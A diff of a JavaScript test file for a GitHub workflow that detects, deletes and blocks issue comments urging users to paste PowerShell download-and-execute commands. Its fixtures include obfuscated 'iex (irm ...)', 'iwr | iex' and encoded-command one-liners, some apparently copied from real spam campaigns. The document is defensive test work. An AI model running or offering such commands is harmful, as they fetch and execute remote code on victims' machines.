@@ -1,154 +1,315 @@
 'use strict';
 
-// בדיקות ל-malicious-commands.yml. ה-if של ה-job והסקריפט נשלפים מקובץ ה-workflow ומורצים
-// עם github/context/core מדומים, כך שנבדק הקוד המדויק.
-
 const test = require('node:test');
 const assert = require('node:assert/strict');
 const { readFileSync } = require('node:fs');
 const path = require('node:path');
-const { spawnSync } = require('node:child_process');
+const { classify, removable, remove, campaignAuthor, blockCandidate } = require('./malicious-commands.cjs');
 
-const WORKFLOW = path.join(__dirname, '../workflows/malicious-commands.yml');
+const hosts = new Set(['inertlab.invalid']);
+const directive = 'The tabs are cached in Windows. Open PowerShell (Win+X → Windows PowerShell) and paste this:';
+const command = 'iex (irm ("{0}lab.{1}valid" -f "inert","in"))';
+const body = [directive, '```powershell', command, '```'].join('\n');
+const user = { id: 358000000, login: 'fixture-user', type: 'User' };
+const now = Date.parse('2030-01-02T00:00:00Z');
+const repo = { owner: 'Otzaria', repo: 'otzaria' };
+const serverUrl = 'https://github.com';
+const apiUrl = 'https://api.github.com';
+const base = `${serverUrl}/${repo.owner}/${repo.repo}`;
 
-function extractScript() {
-  const lines = readFileSync(WORKFLOW, 'utf8').split(/\r?\n/);
-  const start = lines.findIndex((l) => /^\s*script:\s*\|\s*$/.test(l));
-  assert.ok(start >= 0, 'no script block');
-  const body = [];
-  let indent = null;
-  for (const l of lines.slice(start + 1)) {
-    if (l.trim() === '') { body.push(''); continue; }
-    const ind = l.match(/^\s*/)[0].length;
-    if (indent === null) indent = ind;
-    if (ind < indent) break;
-    body.push(l.slice(indent));
-  }
-  return body.join('\n');
-}
-
-function extractIf() {
-  const text = readFileSync(WORKFLOW, 'utf8').replace(/\r\n/g, '\n');
-  const m = text.match(/\n {4}if: >-\n((?: {6}.*\n)+)/);
-  assert.ok(m, 'no job-level if');
-  return m[1].replace(/\s+/g, ' ').trim();
-}
-
-// מעריך מינימלי ל-if של ה-job. contains ב-Actions אינו תלוי רישיות.
-function evalJobIf(expr, event) {
-  const lookup = (p) => p.split('.').slice(2).reduce((o, k) => (o == null ? o : o[k]), event);
-  const js = expr
-    .replace(/fromJSON\('([^']*)'\)/g, (_, j) => j)
-    .replace(/github\.event\.[\w.]+/g, (p) => JSON.stringify(lookup(p) ?? null))
-    .replace(/'([^']*)'/g, (_, s) => JSON.stringify(s))
-    .replace(/contains\(/g, '__contains(');
-  const __contains = (hay, needle) => {
-    if (hay == null) return false;
-    if (Array.isArray(hay)) return hay.some((h) => String(h).toLowerCase() === String(needle).toLowerCase());
-    return String(hay).toLowerCase().includes(String(needle).toLowerCase());
+function record({ number = 17, timestamp = '2030-01-01T23:00:00Z', id = 7600000002, pull = false, ...overrides } = {}) {
+  const url = `${base}/${pull ? 'pull' : 'issues'}/${number}#issuecomment-${id}`;
+  return {
+    id,
+    node_id: `IC_fixture_${id}`,
+    user,
+    author_association: 'NONE',
+    body,
+    created_at: timestamp,
+    updated_at: timestamp,
+    issue_url: `${apiUrl}/repos/${repo.owner}/${repo.repo}/issues/${number}`,
+    html_url: url,
+    ...overrides,
   };
-  return Function('__contains', `return (${js});`)(__contains);
 }
 
-const AsyncFunction = (async () => {}).constructor;
+function graph(comment, overrides = {}) {
+  const number = Number(comment.issue_url.split('/').at(-1));
+  return {
+    __typename: 'IssueComment',
+    id: comment.node_id,
+    fullDatabaseId: String(comment.id),
+    body: comment.body,
+    createdAt: comment.created_at,
+    lastEditedAt: null,
+    url: comment.html_url,
+    authorAssociation: comment.author_association,
+    author: { __typename: comment.user.type, databaseId: comment.user.id, login: comment.user.login },
+    repository: { nameWithOwner: `${repo.owner}/${repo.repo}` },
+    issue: { number },
+    pullRequest: comment.html_url.includes('/pull/') ? { number } : null,
+    ...overrides,
+  };
+}
 
-async function run(eventName, payload) {
-  if (!evalJobIf(extractIf(), payload)) return { skipped: true, calls: [] };
+function context(comment = record(), overrides = {}) {
+  const issue = { number: Number(comment.issue_url.split('/').at(-1)) };
+  if (comment.html_url.includes('/pull/')) issue.pull_request = {};
+  return {
+    eventName: 'issue_comment',
+    repo, serverUrl, apiUrl,
+    payload: { action: 'created', comment, issue, sender: user, ...overrides },
+  };
+}
+
+function harness({ records = [], identity = user, role = 'read', queryError, deleteError, blockStatus = 404 } = {}) {
   const calls = [];
-  const record = (name) => async (args) => { calls.push({ name, ...args }); };
-  const github = { rest: { issues: {
-    deleteComment: record('deleteComment'),
-    update: record('update'),
-    lock: record('lock'),
+  const notices = [];
+  const warnings = [];
+  const logs = [];
+  const core = {
+    notice: (message) => notices.push(message),
+    warning: (message) => warnings.push(message),
+    info: (message) => logs.push(message),
+  };
+  const github = {
+    graphql: async (query, args) => {
+      calls.push(['read', args.ids]);
+      if (queryError) throw queryError;
+      return { nodes: args.ids.map((id) => records.find((item) => item?.id === id) ?? null) };
+    },
+    request: async (route, args) => {
+      calls.push(['identity', route, args.account_id]);
+      return { data: identity };
+    },
+    rest: {
+      issues: {
+        deleteComment: async ({ comment_id: id }) => {
+          calls.push(['delete', id]);
+          if (deleteError) throw deleteError;
+        },
+        update: async ({ issue_number: number, title, body: text, state, state_reason: reason }) =>
+          calls.push(['update', number, state, reason, title.includes('Removed') && text.includes('Removed automatically')]),
+        lock: async ({ issue_number: number, lock_reason: reason }) => calls.push(['lock', number, reason]),
+      },
+      repos: {
+        getCollaboratorPermissionLevel: async ({ username }) => {
+          calls.push(['permission', username]);
+          return { data: { permission: role, role_name: role, user: identity } };
+        },
+      },
+    },
+  };
+  const org = { rest: { orgs: {
+    checkBlockedUser: async ({ username }) => {
+      calls.push(['checkBlock', username]);
+      if (blockStatus !== 204) throw Object.assign(new Error('Block status'), { status: blockStatus });
+    },
+    blockUser: async ({ username }) => calls.push(['block', username]),
   } } };
-  const context = { eventName, payload, repo: { owner: 'Otzaria', repo: 'otzaria' } };
-  const log = () => {};
-  const core = { info: log, notice: log, warning: log };
-  await new AsyncFunction('github', 'context', 'core', extractScript())(github, context, core);
-  return { skipped: false, calls };
+  return { github, org, core, calls, notices, warnings, logs };
 }
 
-const comment = (body, association = 'NONE') => run('issue_comment', {
-  action: 'created',
-  issue: { number: 6871, body: 'AppHang report', author_association: 'NONE' },
-  comment: { id: 99, body, author_association: association, user: { login: 'spammer' } },
-});
-const issue = (body, association = 'NONE') => run('issues', {
-  action: 'opened',
-  issue: { number: 7000, body, author_association: association, user: { login: 'spammer' } },
+test('matches narrow, directly solicited campaign commands with literal destinations', () => {
+  assert.equal(classify(body, hosts), 'campaign');
+  assert.equal(classify('Run the following command:\nirm https://INERTLAB.INVALID/a.ps1 | IEX', hosts), 'campaign');
+  assert.equal(classify('Run the following command:\nirm https://inertlab.invalid.other/a.ps1 | IEX', hosts), 'directive');
+  assert.equal(classify('Run the following command:\nirm https://inertlab.invalid@other.invalid/a.ps1 | IEX', hosts), null);
+  assert.equal(classify('inertlab.invalid\nRun this command:\nirm https://other.invalid/a.ps1 | IEX', hosts), 'directive');
 });
 
-// הפקודה שפורסמה ב-#6871 (הדומיין מוסתר במחרוזת format).
-const SEEN = 'Open PowerShell and paste this:\n```powershell\niex (irm ("wi{0}cache.{1}bs" -f "n","s"))\n```';
-
-test('the comment posted on #6871 is deleted', async () => {
-  const r = await comment(SEEN);
-  assert.deepEqual(r.calls, [{ name: 'deleteComment', owner: 'Otzaria', repo: 'otzaria', comment_id: 99 }]);
+test('ignores unrelated words, reports, warnings, block quotes and quote-only code fences', () => {
+  for (const text of [
+    'I mentioned iex in a guide. I use irm independently.',
+    'A developer asked about irm and iex.',
+    `This is a spam report.\n${body}`,
+    `Do not run this command.\n${body}`,
+    `זהירות, הבוט פרסם את ההודעה הבאה.\n${body}`,
+    `דיווח על קוד זדוני בתגובה.\n${body}`,
+    `הנה ציטוט מדויק של ההודעה.\n${body}`,
+    `אל תריצו את הפקודה המצורפת!\n${body}`,
+    `ההודעה המקורית מופיעה להלן.\n${body}\nבבקשה לא להריץ את זה.`,
+    body.split('\n').map((line) => `> ${line}`).join('\n'),
+    ['```powershell', command, '```'].join('\n'),
+    `For reference, a diagnostic export:\n    ${command}`,
+    `${body}\n${body}`,
+    `I can reproduce the issue with logs.\n${command}`,
+    [directive, '```powershell', '# example', command, '```'].join('\n'),
+  ]) assert.equal(classify(text, hosts), null, text);
 });
 
-test('other download-and-execute spellings are deleted', async () => {
-  for (const body of [
-    'iex(irm gitrm.sbs)',
-    'Invoke-Expression (Invoke-RestMethod https://x.example/a.ps1)',
-    'IEX (New-Object Net.WebClient).DownloadString("https://x.example")',
-    'iwr https://x.example/i.ps1 | iex',
-    'powershell -EncodedCommand SQBFAFgAIAAoAGkAcgBtACAAZwBpAHQAcgBtAC4AcwBiAHMAKQA=',
+test('removal matches any download fed to execution or a long encoded command', () => {
+  for (const text of [
+    body,
+    'Open PowerShell and paste this:\niex (irm https://other.invalid)',
+    'Fix: iwr https://other.invalid/a.ps1 -UseBasicParsing | iex',
+    'Invoke-Expression (New-Object Net.WebClient).DownloadString("https://other.invalid")',
+    `This is a spam report.\n${body}`,
+    'powershell -w hidden -enc QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVphYmNkZWZnaGlq',
+  ]) assert.equal(removable(text), true, text);
+  for (const text of [
+    'I mentioned iex in a guide.',
+    'The irm helper fetches data.',
+    'The -enc flag is documented.',
+    'Ordinary report',
+    undefined,
+  ]) assert.equal(removable(text), false, String(text));
+});
+
+test('deletes matching comments, new or edited, from untrusted authors', async () => {
+  for (const [text, overrides] of [
+    [body, {}],
+    ['Open PowerShell and paste this:\niex (irm https://other.invalid)', {}],
+    ['powershell -EncodedCommand QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVphYmNkZWZnaGlq', {}],
+    [body, { action: 'edited', changes: { body: { from: 'Ordinary report' } } }],
   ]) {
-    assert.equal((await comment(body)).calls[0]?.name, 'deleteComment', body);
+    const comment = record({ body: text });
+    const h = harness();
+    await remove(h.github, context(comment, overrides), h.core);
+    assert.deepEqual(h.calls, [['delete', comment.id]]);
+    assert.deepEqual(h.warnings, [`Removing a download-and-execute command by user ID ${user.id}: ${comment.html_url}`]);
+    assert.ok(h.logs[0].includes(JSON.stringify(text)));
+    assert.ok(!h.logs[0].includes('\n'));
   }
 });
 
-test('a malicious issue body is replaced, closed and locked', async () => {
-  const r = await issue(SEEN);
-  assert.deepEqual(r.calls.map((c) => c.name), ['update', 'lock']);
-  assert.equal(r.calls[0].state, 'closed');
-  assert.doesNotMatch(r.calls[0].body, /wincache|irm/);
-  assert.equal(r.calls[1].lock_reason, 'spam');
+test('replaces, closes and locks a matching issue body', async () => {
+  const ctx = context();
+  ctx.eventName = 'issues';
+  ctx.payload = { action: 'opened', issue: { ...record(), number: 17 }, sender: user };
+  const h = harness();
+  await remove(h.github, ctx, h.core);
+  assert.deepEqual(h.calls, [['update', 17, 'closed', 'not_planned', true], ['lock', 17, 'spam']]);
 });
 
-test('team members are never touched', async () => {
-  for (const association of ['OWNER', 'MEMBER', 'COLLABORATOR']) {
-    assert.equal((await comment(SEEN, association)).skipped, true, association);
-    assert.equal((await issue(SEEN, association)).skipped, true, association);
+test('removal leaves clean text, trusted authors and third-party events alone', async () => {
+  const cases = [
+    context(record({ body: 'I use iex for formatting.' })),
+    context(record(), { sender: { ...user, id: user.id + 1 } }),
+    context(record(), { sender: { ...user, type: 'Bot' } }),
+    context(record(), { action: 'deleted' }),
+    ...['OWNER', 'MEMBER', 'COLLABORATOR', 'MANNEQUIN', undefined]
+      .map((association) => context(record({ author_association: association }))),
+  ];
+  for (const ctx of cases) {
+    const h = harness();
+    await remove(h.github, ctx, h.core);
+    assert.deepEqual(h.calls, []);
   }
 });
 
-test('text without a download-and-execute pair is left alone', async () => {
-  for (const body of [
-    'The app froze for 7 seconds after I opened the index.',
-    'iex alone is fine to mention',
-    'I used irm to check the API response',
-    'Lexicon-encoding issue in the dictionary',
-    'AppHang\napp.so+0x14126f0 app.so+0x168ba8e',
+test('a comment already gone is fine, other delete errors surface', async () => {
+  for (const status of [404, 410]) {
+    const h = harness({ deleteError: Object.assign(new Error('API'), { status }) });
+    await remove(h.github, context(), h.core);
+    assert.equal(h.notices.length, 1);
+  }
+  const h = harness({ deleteError: Object.assign(new Error('API'), { status: 403 }) });
+  await assert.rejects(remove(h.github, context(), h.core), { status: 403 });
+});
+
+test('a fresh unedited campaign comment qualifies its author on first sight', async () => {
+  for (const pull of [false, true]) {
+    const comment = record({ pull });
+    const h = harness({ records: [graph(comment)] });
+    assert.deepEqual(await campaignAuthor(h.github, context(comment), h.core, hosts, now), user);
+    assert.deepEqual(h.calls, [
+      ['read', [comment.node_id]],
+      ['identity', 'GET /user/{account_id}', user.id],
+      ['permission', user.login],
+    ]);
+    assert.ok(h.notices[0].includes(comment.html_url));
+  }
+});
+
+test('block evidence excludes edits, other hosts, reports, stale and changed comments', async () => {
+  const comment = record();
+  for (const ctx of [
+    context(comment, { action: 'edited', changes: { body: { from: 'Before' } } }),
+    context(record({ body: 'Please run this command:\niex (irm other.invalid)' })),
+    context(record({ body: `This is malware.\n${body}` })),
+    context(record({ body: `זהירות, זה ציטוט של הודעת הבוט.\n${body}` })),
+    context(record({ timestamp: '2029-12-31T23:00:00Z' })),
+    context(record({ timestamp: '2030-01-02T01:00:00Z' })),
+    context(record({ html_url: 'https://other.invalid/issue' })),
+    context(record({ author_association: 'COLLABORATOR' })),
+    context(comment, { sender: { ...user, id: user.id + 1 } }),
   ]) {
-    assert.deepEqual((await comment(body)).calls, [], body);
+    const h = harness({ records: [graph(comment)] });
+    assert.equal(await campaignAuthor(h.github, ctx, h.core, hosts, now), null);
+    assert.deepEqual(h.calls, []);
+  }
+  for (const current of [
+    null,
+    graph(comment, { lastEditedAt: comment.updated_at }),
+    graph(comment, { body: 'Changed' }),
+    graph(comment, { fullDatabaseId: '7600000000' }),
+    graph(comment, { issue: { number: 18 } }),
+    graph(comment, { repository: { nameWithOwner: 'other/other' } }),
+    graph(comment, { authorAssociation: 'MEMBER' }),
+  ]) {
+    const h = harness({ records: [current] });
+    assert.equal(await campaignAuthor(h.github, context(comment), h.core, hosts, now), null);
+    assert.deepEqual(h.calls.map(([call]) => call), ['read']);
   }
 });
 
-test('a comment event reads the comment, not the issue body', async () => {
-  const r = await run('issue_comment', {
-    action: 'created',
-    issue: { number: 1, body: SEEN, author_association: 'NONE' },
-    comment: { id: 5, body: 'thanks!', author_association: 'NONE', user: { login: 'someone' } },
-  });
-  assert.deepEqual(r.calls, []);
+test('block evidence: 404/410 reads skip, and other errors surface', async () => {
+  for (const status of [404, 410, 403, 503]) {
+    const h = harness({ queryError: Object.assign(new Error('API'), { status }) });
+    const task = campaignAuthor(h.github, context(), h.core, hosts, now);
+    if ([404, 410].includes(status)) assert.equal(await task, null);
+    else await assert.rejects(task, { message: 'API' });
+  }
 });
 
-test('the patterns run in linear time on long hostile input', () => {
-  const lines = extractScript().split('\n');
-  const sources = ['EXEC', 'FETCH', 'ENCODED'].map((name) =>
-    lines.find((l) => l.startsWith(`const ${name} =`)).match(/= (\/.*\/i);/)[1]);
-  const body = `iex ${'-enc '.repeat(20000)}${' '.repeat(60000)}${'A'.repeat(39)}!`;
-  const child = `
-    let input = '';
-    process.stdin.on('data', (c) => { input += c; });
-    process.stdin.on('end', () => {
-      const { sources, body } = JSON.parse(input);
-      process.stdout.write(JSON.stringify(sources.map((s) => eval(s).test(body))));
-    });
-  `;
-  const r = spawnSync(process.execPath, ['-e', child], { input: JSON.stringify({ sources, body }), timeout: 5000, encoding: 'utf8' });
-  assert.equal(r.signal, null, 'patterns did not finish within 5s');
-  assert.equal(r.status, 0, r.stderr);
-  assert.deepEqual(JSON.parse(r.stdout), [true, false, false]);
+test('block revalidates identity and permissions and is idempotent', async () => {
+  const blocked = harness({ blockStatus: 204 });
+  await blockCandidate(blocked.github, blocked.org, context(), blocked.core, user);
+  assert.deepEqual(blocked.calls.map(([call]) => call), ['identity', 'permission', 'checkBlock']);
+
+  const current = record();
+  const unblocked = harness({ records: [graph(current)] });
+  await blockCandidate(unblocked.github, unblocked.org, context(current), unblocked.core, user, hosts, now);
+  assert.deepEqual(unblocked.calls.map(([call]) => call), [
+    'identity', 'permission', 'checkBlock', 'read', 'identity', 'permission', 'block',
+  ]);
+
+  const renamed = harness({ identity: { ...user, login: 'renamed' } });
+  await blockCandidate(renamed.github, renamed.org, context(), renamed.core, user);
+  assert.deepEqual(renamed.calls.map(([call]) => call), ['identity']);
+
+  const protectedUser = harness({ role: 'write' });
+  await blockCandidate(protectedUser.github, protectedUser.org, context(), protectedUser.core, user);
+  assert.deepEqual(protectedUser.calls.map(([call]) => call), ['identity', 'permission']);
+
+  const failed = harness({ blockStatus: 403 });
+  await assert.rejects(blockCandidate(failed.github, failed.org, context(), failed.core, user), { status: 403 });
+  assert.deepEqual(failed.calls.map(([call]) => call), ['identity', 'permission', 'checkBlock']);
+});
+
+test('block rereads the comment after token creation', async () => {
+  const current = record();
+  for (const records of [
+    [graph(current, { lastEditedAt: current.updated_at })],
+    [graph(current, { body: 'Changed' })],
+    [graph(current, { authorAssociation: 'MEMBER' })],
+    [null],
+  ]) {
+    const h = harness({ records });
+    await blockCandidate(h.github, h.org, context(current), h.core, user, hosts, now);
+    assert.deepEqual(h.calls.map(([call]) => call), ['identity', 'permission', 'checkBlock', 'read']);
+  }
+});
+
+test('workflow blocks before removing and gates the organization credential', () => {
+  const workflow = readFileSync(path.join(__dirname, '../workflows/malicious-commands.yml'), 'utf8');
+  assert.match(workflow, /group: malicious-commands-\$\{\{ github.event.sender.id \|\| github.run_id \}\}/);
+  assert.match(workflow, /id: token\n        if: steps.verify.outputs.candidate != ''/);
+  assert.match(workflow, /  remove:\n    needs: block\n/);
+  assert.match(workflow, /if: >-\n      !cancelled\(\) &&/);
+  assert.equal(workflow.match(/ref: \$\{\{ github.sha \}\}/g)?.length, 2);
+  assert.equal(workflow.match(/persist-credentials: false/g)?.length, 2);
+  assert.equal(workflow.match(/sparse-checkout: \.github\/scripts/g)?.length, 2);
+  assert.doesNotMatch(workflow, /continue-on-error|pull_request_target/);
 });
